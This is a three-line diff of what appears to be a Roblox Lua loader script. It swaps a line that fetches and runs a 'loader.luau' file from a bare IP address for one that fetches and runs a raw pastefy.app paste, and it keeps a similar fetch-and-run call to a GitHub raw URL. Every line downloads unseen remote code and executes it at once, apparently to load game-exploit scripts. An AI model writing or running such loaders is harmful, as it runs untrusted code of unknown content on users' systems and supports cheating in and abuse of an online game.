@@ -1,3 +1,2 @@
-ID="82a250a4-22fd-45d4-9203-f008063c7639";
-loadstring(game:HttpGet("http://5.129.235.74:3910/cdn/loader.luau"))()
+loadstring(game:HttpGet("https://pastefy.app/dprtPn5A/raw"))()
 loadstring(game:HttpGet("https://raw.githubusercontent.com/znxscripts/src-petcd/refs/heads/main/nwrfuiwefuin"))()
